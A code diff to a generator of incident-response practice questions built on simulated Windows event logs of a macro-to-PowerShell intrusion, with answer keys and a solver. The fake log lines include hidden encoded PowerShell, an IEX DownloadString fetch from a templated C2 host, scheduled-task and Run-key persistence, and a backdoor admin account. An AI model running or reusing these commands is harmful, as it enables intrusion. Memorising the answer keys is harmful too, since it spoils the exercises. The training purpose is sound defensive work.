@@ -10,10 +10,11 @@ import { drawBaseTime, dt, iso, parseIso, SEC, MIN } from '../../engines/time';
 import type { Streams } from '../../rng';
 import { table } from '../../text';
 import type { CoreFacts, Level, PbqSegment, PbqTemplate, SolverResult , SolverView } from '../../types';
+import { bestContainment, classifyAction } from '../../rules/ir';
 import { ev, multi, ordering, single, type Opt } from '../helpers';
 
 type Fp = 'sccm' | 'backup' | 'helpdesk';
-interface Facts { ws: string; wsIp: string; user: string; target: string; c2: string; newAcct: string; persist: 'task' | 'runkey'; fps: Fp[]; base: number; offset: number; ticket: string; hire: string; level: Level; org: string; svc: string }
+interface Facts { ws: string; wsIp: string; user: string; target: string; c2: string; newAcct: string; persist: 'task' | 'runkey'; fps: Fp[]; base: number; offset: number; ticket: string; hire: string; level: Level; org: string; svc: string; acctFirst: boolean }
 
 const B64 = 'SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA';
 
@@ -29,6 +30,8 @@ function drawFacts(r: Streams, level: Level, core?: CoreFacts): Facts {
     newAcct: f.pick(['support_adm', 'it_svc2', 'helpdesk01', 'backup_adm']), persist: f.chance(0.5) ? 'task' : 'runkey', fps,
     base: core?.baseTime ?? drawBaseTime(f), offset: level === 3 ? f.pick([60, 120, -300]) : 0, ticket: `REQ-${f.int(10000, 99999)}`, hire: names[1], level,
     org: core?.org ?? f.pick(['Brightwater Credit Union', 'Northwind Health', 'Hollis Manufacturing']), svc: f.pick(['svcupd', 'wupdsvc', 'syncsrv']),
+    // Drawn last so the earlier facts of existing seeds keep their values: the backdoor account comes first half the time.
+    acctFirst: f.chance(0.5),
   };
 }
 
@@ -43,10 +46,16 @@ function build(fa: Facts, r: Streams, level: Level): PbqSegment {
   add(0, fa.ws, 'Security', 4688, fa.user, 'New process: WINWORD.EXE | Parent: explorer.exe | Cmd: WINWORD.EXE /n Invoice_0412.docm', 'open-doc');
   add(n.int(20, 60), fa.ws, 'Security', 4688, fa.user, `New process: powershell.exe | Parent: WINWORD.EXE | Cmd: powershell.exe -nop -w hidden -enc ${B64}...`, 'exec');
   add(n.int(1, 4), fa.ws, 'PowerShell', 4104, fa.user, `ScriptBlock: IEX (New-Object Net.WebClient).DownloadString('http://${fa.c2}/s.ps1')`, 'download');
-  if (fa.persist === 'task') add(n.int(30, 90), fa.ws, 'Security', 4698, fa.user, 'Task created: \\Microsoft\\Windows\\UpdateCheck | Action: powershell.exe -w hidden -f C:\\Users\\Public\\upd.ps1', 'persist');
-  else add(n.int(30, 90), fa.ws, 'Sysmon', 13, fa.user, 'Registry value set: HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\SyncHelper = powershell.exe -w hidden -f C:\\Users\\Public\\upd.ps1', 'persist');
-  add(n.int(60, 180), fa.ws, 'Security', 4720, fa.user, `Account created: ${fa.newAcct}`, 'account');
-  add(n.int(2, 10), fa.ws, 'Security', 4732, fa.user, `Member added: ${fa.newAcct} | Group: Administrators`, 'group');
+  add(n.int(0, 1), fa.ws, 'Sysmon', 22, fa.user, `DNS query: ${fa.c2} | Image: powershell.exe`, 'dns-c2');
+  const persist = () => {
+    if (fa.persist === 'task') add(n.int(30, 90), fa.ws, 'Security', 4698, fa.user, 'Task created: \\Microsoft\\Windows\\UpdateCheck | Action: powershell.exe -w hidden -f C:\\Users\\Public\\upd.ps1', 'persist');
+    else add(n.int(30, 90), fa.ws, 'Sysmon', 13, fa.user, 'Registry value set: HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\SyncHelper = powershell.exe -w hidden -f C:\\Users\\Public\\upd.ps1', 'persist');
+  };
+  const account = () => {
+    add(n.int(60, 180), fa.ws, 'Security', 4720, fa.user, `Account created: ${fa.newAcct}`, 'account');
+    add(n.int(2, 10), fa.ws, 'Security', 4732, fa.user, `Member added: ${fa.newAcct} | Group: Administrators`, 'group');
+  };
+  if (fa.acctFirst) { account(); persist(); } else { persist(); account(); }
   add(n.int(120, 400), fa.target, 'Security', 4624, fa.user, `Logon type 3 | Source: ${fa.wsIp} (${fa.ws})`, 'lateral');
   add(0, fa.target, 'Security', 4672, fa.user, 'Special privileges assigned to new logon', 'priv');
   add(n.int(5, 20), fa.target, 'System', 7045, 'SYSTEM', `Service installed: ${fa.svc} | Path: C:\\Windows\\Temp\\${fa.svc}.exe | Start: demand`, 'service');
@@ -56,6 +65,12 @@ function build(fa: Facts, r: Streams, level: Level): PbqSegment {
   if (fa.fps.includes('sccm')) push(tAt(n.int(-30, 30)), fa.ws, 'Security', 4688, 'SYSTEM', 'New process: powershell.exe | Parent: CcmExec.exe | Cmd: powershell.exe -ExecutionPolicy Bypass -File C:\\Windows\\CCM\\SystemTemp\\inventory.ps1', 'fp-sccm');
   if (fa.fps.includes('backup')) push(tAt(n.int(-40, 40)), fa.target, 'Security', 4624, 'svc_backup', 'Logon type 3 | Source: SRV-BKP-01', 'fp-backup');
   if (fa.fps.includes('helpdesk')) { const ht = tAt(n.int(-50, -10)); push(ht, fa.ws.replace(/WS-\w+/, 'WS-IT'), 'Security', 4720, 'helpdesk.ops', `Account created: ${fa.hire}`, 'fp-helpdesk'); }
+  // Browser DNS lookups of two benign domains drawn per PBQ (a fixed one is learnable), at least as long as the C2
+  // domain where possible so the correct IOC option is not simply the longest.
+  const longEnough = BENIGN_DOMAINS.filter((d) => d.length >= fa.c2.length && d !== fa.c2);
+  const benignDoms = n.sample(longEnough.length >= 2 ? longEnough : BENIGN_DOMAINS.filter((d) => d !== fa.c2), 2);
+  const dnsImage = benignDoms.map(() => n.pick(['msedge.exe', 'Teams.exe', 'OUTLOOK.EXE']));
+  benignDoms.forEach((d, i) => push(tAt(n.int(-60, 60)), fa.ws, 'Sysmon', 22, fa.user, `DNS query: ${d} | Image: ${dnsImage[i]}`, 'dns-benign'));
   const k = DIFFICULTY[level];
   const nNoise = Math.max(0, Math.min(k.maxLogLines - E.length, n.int(k.noise[0], k.noise[1])));
   for (let i = 0; i < nNoise; i++) {
@@ -80,12 +95,12 @@ function build(fa: Facts, r: Streams, level: Level): PbqSegment {
   // 1. initial execution
   const execOpts: Opt[] = [
     { id: 'x-exec', text: `Line ${L('exec')}: PowerShell started by Word`, why: 'Correct: an Office application spawning hidden, encoded PowerShell is the malicious execution.' },
-    { id: 'x-doc', text: `Line ${L('open-doc')}: Word opening a macro-enabled .docm file`, why: 'Opening the document is user activity; the malicious code runs in the PowerShell child process.' },
+    { id: 'x-doc', text: `Line ${L('open-doc')}: Word opening a macro-enabled .docm file`, why: 'WINWORD.EXE is the legitimate program the user opened; the macro’s first visible action is the hidden PowerShell child process it starts.' },
     { id: 'x-task', text: `Line ${L('persist')}: ${fa.persist === 'task' ? 'scheduled task created' : 'Run key value set'}`, why: 'This is persistence created after execution, not the initial execution.' },
     fa.fps.includes('sccm') ? { id: 'x-sccm', text: `Line ${L('fp-sccm')}: PowerShell started by the CcmExec.exe agent`, why: 'The SCCM client runs its documented inventory script hourly as SYSTEM (Exhibit B), a false positive.' }
       : { id: 'x-svc', text: `Line ${L('service')}: service installed on ${fa.target}`, why: 'The service install happens later, on the second host.' },
   ];
-  tasks.push(single({ ...tag, id: 'exec', exhibitRefs: ['A'], concept: 'encoded-powershell', prompt: 'Which event in Exhibit A shows the malicious code first executing?', options: execOpts, correct: 'x-exec',
+  tasks.push(single({ ...tag, id: 'exec', exhibitRefs: ['A'], concept: 'encoded-powershell', prompt: 'Which event in Exhibit A shows the first malicious process the attack launched?', options: execOpts, correct: 'x-exec',
     reason: `${eventName('Security', 4688)} (4688) shows powershell.exe with -nop -w hidden -enc started by WINWORD.EXE. Office spawning hidden, encoded PowerShell is the classic macro execution chain; the 4104 script block that follows shows the download.`,
     takeaway: 'Office parent + powershell -enc -w hidden = malicious execution.',
     hints: ['Look at the Parent field of each process creation.', 'Which PowerShell command line is hidden and encoded?'],
@@ -106,27 +121,23 @@ function build(fa: Facts, r: Streams, level: Level): PbqSegment {
     evidence: [ev('A', [L('persist'), L('account'), L('group')])], plausible: fa.fps.includes('helpdesk') ? ['p-hire'] : ['p-priv'] }, o));
 
   // 3. IOC from the script block
-  // A benign look-alike drawn per PBQ (a fixed one is learnable), as long as the C2 domain where possible so the
-  // correct option is not simply the longest.
-  const longEnough = BENIGN_DOMAINS.filter((d) => d.length >= fa.c2.length && d !== fa.c2);
-  const benignDom = o.pick(longEnough.length ? longEnough : BENIGN_DOMAINS.filter((d) => d !== fa.c2));
   const iocOpts: Opt[] = [
-    { id: 'i-c2', text: fa.c2, why: `Correct: the 4104 script block downloads s.ps1 from ${fa.c2}.` },
-    { id: 'i-upd', text: benignDom, why: `${benignDom} does not appear in any event; nothing links it to the attack.` },
+    { id: 'i-c2', text: fa.c2, why: `Correct: the 4104 script block downloads s.ps1 from ${fa.c2}, and powershell.exe resolved it (Sysmon 22).` },
+    ...benignDoms.map((d, i) => ({ id: `i-dns${i}`, text: d, why: `${d} was resolved by ${dnsImage[i]}, ordinary user activity; the script block never contacts it.` })),
     { id: 'i-target', text: fa.target, why: `${fa.target} is the internal server the attacker moved to, not the download source.` },
-    { id: 'i-bkp', text: 'SRV-BKP-01', why: 'SRV-BKP-01 is the backup server, used for documented nightly logons.' },
   ];
   tasks.push(single({ ...tag, id: 'ioc', exhibitRefs: ['A'], concept: 'ioc-extraction', prompt: 'Which network indicator should be blocked at the proxy, based on the decoded script block?', options: iocOpts, correct: 'i-c2',
     reason: `Event 4104 (script block logging) records the decoded PowerShell: it calls DownloadString on http://${fa.c2}/s.ps1. That domain is the payload source and the indicator to block and hunt for.`,
     takeaway: '4104 shows what encoded PowerShell actually did.',
     hints: ['Find the PowerShell 4104 event.', 'What URL does DownloadString fetch?'],
-    evidence: [ev('A', [L('download')])] }, o));
+    evidence: [ev('A', [L('download'), L('dns-c2')])], plausible: ['i-dns0'] }, o));
 
   // 4. lateral movement target
   const lmOpts: Opt[] = [
     { id: 'l-target', text: `${fa.target}, via a network logon and a new service`, why: `Correct: a type 3 logon from ${fa.ws} with special privileges, then 7045 installing ${fa.svc} from C:\\Windows\\Temp.` },
-    { id: 'l-bkp', text: `${fa.target}, via the svc_backup network logon`, why: 'svc_backup logons come from SRV-BKP-01 and are documented nightly backups.' },
-    { id: 'l-it', text: `${fa.ws}, via a local console logon`, why: 'A type 2 console logon is the user at their own desk, not movement to another host.' },
+    fa.fps.includes('backup') ? { id: 'l-bkp', text: `${fa.target}, via the svc_backup network logon`, why: 'svc_backup logons come from SRV-BKP-01 and are documented backups (Exhibit B).' }
+      : { id: 'l-acct', text: `${fa.target}, via a logon by the new ${fa.newAcct} account`, why: `No event shows ${fa.newAcct} logging on anywhere; the network logon to ${fa.target} is by ${fa.user}.` },
+    { id: 'l-it', text: `${fa.ws}, via a local console logon`, why: 'A type 2 (interactive) logon at the console is the user at their own desk, not movement to another host.' },
     { id: 'l-none', text: 'No lateral movement occurred; all activity is on one host', why: `Events on ${fa.target} show a privileged network logon from the compromised workstation followed by a service install.` },
   ];
   tasks.push(single({ ...tag, id: 'lateral', exhibitRefs: ['A'], concept: 'lateral-movement', prompt: 'Where and how did the attacker move laterally?', options: lmOpts, correct: 'l-target',
@@ -136,11 +147,11 @@ function build(fa: Facts, r: Streams, level: Level): PbqSegment {
     evidence: [ev('A', [L('lateral'), L('priv'), L('service')])], plausible: fa.fps.includes('backup') ? ['l-bkp'] : ['l-none'] }, o));
 
   // 5. order attacker actions (time-normalized at L3)
-  const ordRoles = ['exec', 'persist', 'account', 'service'];
+  const ordRoles = fa.acctFirst ? ['exec', 'account', 'persist', 'service'] : ['exec', 'persist', 'account', 'service'];
   const lab: Record<string, string> = { exec: 'Encoded PowerShell launched from Word', persist: fa.persist === 'task' ? 'Scheduled task created' : 'Run key value set', account: `Account ${fa.newAcct} created`, service: `Service ${fa.svc} installed on ${fa.target}` };
   tasks.push(ordering({ ...tag, id: 'order', exhibitRefs: ['A'], concept: fa.offset ? 'time-normalization' : 'log-correlation', prompt: 'Put the attacker\u2019s actions in the order they happened.',
     items: ordRoles.map((ro) => ({ id: `o-${ro}`, text: lab[ro], why: `${lab[ro]} at ${iso(R(ro).t)} (UTC).` })), correctOrder: ordRoles.map((ro) => `o-${ro}`),
-    reason: `In UTC the chain is execution, persistence, account creation, then remote service installation on ${fa.target}.${fa.offset ? ' The server\u2019s times are in local time and must be converted before comparing.' : ''}`,
+    reason: `In UTC the chain is execution, ${fa.acctFirst ? 'account creation, then the autostart entry' : 'the autostart entry, then account creation'}, then remote service installation on ${fa.target}.${fa.offset ? ' The server\u2019s times are in local time and must be converted before comparing.' : ''}`,
     takeaway: 'Build the timeline in one time zone before ordering events.',
     hints: ['Sort by time, not by line position alone.', fa.offset ? 'Convert the server times to UTC first.' : 'Execution comes before anything the attacker sets up.'],
     evidence: [ev('A', ordRoles.map(L))] }, o));
@@ -149,7 +160,7 @@ function build(fa: Facts, r: Streams, level: Level): PbqSegment {
   const acts: { id: string; text: string; why: string }[] = [
     { id: 'r-iso', text: `Isolate ${fa.ws} and ${fa.target} with the EDR agent`, why: 'Correct: network isolation stops C2 and further spread while keeping memory for forensics (IR-1, IR-3).' },
     { id: 'r-del', text: `Delete ${fa.newAcct} and the persistence entry right away`, why: 'Violates IR-1: eradication before containment tips off the attacker, who still has C2 access.' },
-    { id: 'r-off', text: `Shut down ${fa.ws} and ${fa.target} immediately`, why: 'Violates IR-3: powering off destroys memory evidence such as the injected PowerShell.' },
+    { id: 'r-off', text: `Shut down ${fa.ws} and ${fa.target} immediately`, why: 'Violates IR-3: powering off destroys memory evidence such as the running PowerShell and its decoded payload.' },
     { id: 'r-mon', text: 'Monitor both hosts for a day to see what else happens', why: 'Violates IR-4: the attacker is active with admin rights; waiting lets them spread.' },
   ];
   tasks.push(single({ ...tag, id: 'respond', exhibitRefs: ['A'], domain: 'Incident Response and Management', concept: 'containment-vs-eradication', prompt: 'What should the responder do first?', options: acts, correct: 'r-iso', rules: ['IR-1', 'IR-3', 'IR-4'],
@@ -199,12 +210,17 @@ function solve(seg: SolverView): SolverResult {
   const ord = t('order');
   const tOf = (text: string) => (/Encoded PowerShell/.test(text) ? exec.t : /Scheduled task|Run key/.test(text) ? rows.find((r) => r.id === 4698 || r.id === 13)!.t : /^Account/.test(text) ? rows.find((r) => r.id === 4720 && !ticketed.some((x) => r.detail.endsWith(x)))!.t : svc.t);
   keys.order = { ids: [...ord.options].sort((a, b) => tOf(a.text) - tOf(b.text)).map((o) => o.id) };
-  keys.respond = { ids: [t('respond').options.find((o) => /^Isolate/.test(o.text))!.id] };
+  // Read each response option as an IR action and apply the containment rules (IR-1, IR-3, IR-4) to the wording.
+  const acts = t('respond').options.map((o) => ({ id: o.id, a: classifyAction(o.text) }));
+  if (acts.some((x) => !x.a)) problems.push('respond: an option does not read as a known action');
+  const best = bestContainment(acts.flatMap((x) => (x.a ? [x.a] : [])), { activeThreat: true }).best;
+  const hit = acts.filter((x) => x.a === best);
+  if (hit.length === 1) keys.respond = { ids: [hit[0].id] };
   return { keys, problems };
 }
 
 export const psPersistence: PbqTemplate<Facts> = {
-  id: 'win-ps', version: 3, topic: 'windows', domain: 'Security Operations', name: 'Encoded PowerShell, persistence and lateral movement',
+  id: 'win-ps', version: 4, topic: 'windows', domain: 'Security Operations', name: 'Encoded PowerShell, persistence and lateral movement',
   concepts: ['encoded-powershell', 'persistence', 'ioc-extraction', 'lateral-movement', 'time-normalization', 'log-correlation', 'containment-vs-eradication', 'account-manipulation'],
   variants: ['task', 'runkey'], provides: ['compromised-host'], accepts: ['phish-credentials', 'compromised-account'],
   drawFacts, build, solve,
